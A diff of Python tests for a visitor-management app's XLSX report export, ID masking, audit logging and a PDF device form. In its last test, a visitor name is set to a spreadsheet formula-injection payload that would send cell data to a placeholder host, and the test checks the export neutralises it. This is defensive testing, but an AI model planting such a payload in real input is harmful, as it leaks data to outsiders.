@@ -54,15 +54,24 @@ def test_report_filters_and_requires_permission(client, db):
     assert "•" in row["visitor_id_masked"]
 
 
-def test_csv_export_masked_bom_and_audited(client, db):
+def _sheet(content: bytes) -> list[list]:
+    import io
+
+    from openpyxl import load_workbook
+
+    return [list(row) for row in load_workbook(io.BytesIO(content)).active.iter_rows(values_only=True)]
+
+
+def test_xlsx_export_masked_and_audited(client, db):
     v = make_visit(db, start_date=date(2026, 10, 20), status="APPROVED")
     user = make_user(db, "SEKSI_PKL")
     r = client.get(
-        "/api/v1/reports/visits.csv", params={"from": "2026-10-01", "to": "2026-10-31"}, headers=auth_header(user)
+        "/api/v1/reports/visits.xlsx", params={"from": "2026-10-01", "to": "2026-10-31"}, headers=auth_header(user)
     )
-    assert r.status_code == 200 and r.headers["content-type"].startswith("text/csv")
-    assert r.content.startswith(b"\xef\xbb\xbf") and v.ticket_code in r.text
-    assert "3174" not in r.text.replace("3174 ••••", "")  # never the full NIK
+    assert r.status_code == 200 and r.headers["content-type"].startswith("application/vnd.openxmlformats")
+    rows = _sheet(r.content)
+    assert rows[0][0] == "Tiket" and rows[1][0] == v.ticket_code
+    assert "•" in rows[1][5]  # never the full NIK
     e = db.query(AuditEvent).filter_by(action="EXPORT", actor_user_id=user.id).one()
     assert e.detail["from"] == "2026-10-01" and e.detail["rows"] == 1
 
@@ -78,15 +87,42 @@ def test_device_form_pdf(client, db):
     assert r.status_code == 200 and r.content.startswith(b"%PDF") and r.headers["content-type"] == "application/pdf"
 
 
-def test_csv_neutralises_formulas_from_kiosk_input(client, db):
+def _pdf_text(content: bytes) -> str:
+    """The page content streams (fpdf2 deflates them), enough to find plain words."""
+    import re
+    import zlib
+
+    streams = re.findall(rb"stream\r?\n(.*?)\r?\nendstream", content, re.S)
+    return b"".join(zlib.decompress(s) for s in streams if s[:1] == b"x").decode("latin-1")
+
+
+def test_device_form_full_nik_only_with_reveal_permission_and_audited(client, db):
+    from app.audit.models import AuditEvent
+    from app.visitors.models import Visitor
+
+    v = make_visit(db, status="APPROVED")
+    for i in range(12):  # more devices than fit one page: nothing may be cut
+        db.add(VisitDevice(visit_request_id=v.id, type=f"Laptop {i}", brand="Dell", purpose="Konfigurasi"))
+    db.flush()
+    nik = db.get(Visitor, v.visitor_id).id_number
+    admin, guard = make_user(db, "SUPER_ADMIN"), make_user(db, "SECURITY")
+    full = client.get(f"/api/v1/visits/{v.id}/device-form.pdf", headers=auth_header(admin)).content
+    masked = client.get(f"/api/v1/visits/{v.id}/device-form.pdf", headers=auth_header(guard)).content
+    assert nik in _pdf_text(full) and nik not in _pdf_text(masked)
+    assert "Laptop 11" in _pdf_text(full) and "DISETUJUI" in _pdf_text(full)
+    assert db.query(AuditEvent).filter_by(action="VIEW_ID", actor_user_id=admin.id).count() == 1
+    assert db.query(AuditEvent).filter_by(action="VIEW_ID", actor_user_id=guard.id).count() == 0
+
+
+def test_xlsx_neutralises_formulas_from_kiosk_input(client, db):
     from app.visitors.models import Visitor
 
     v = make_visit(db, start_date=date(2026, 10, 20), status="APPROVED")
     db.get(Visitor, v.visitor_id).name = '=HYPERLINK("http://x/?"&A2,"klik")'
     db.flush()
     r = client.get(
-        "/api/v1/reports/visits.csv",
+        "/api/v1/reports/visits.xlsx",
         params={"from": "2026-10-01", "to": "2026-10-31"},
         headers=auth_header(make_user(db, "SEKSI_PKL")),
     )
-    assert "'=HYPERLINK" in r.text and ",=HYPERLINK" not in r.text and '"=HYPERLINK' not in r.text
+    assert _sheet(r.content)[1][4] == '\'=HYPERLINK("http://x/?"&A2,"klik")'  # text, never a live formula
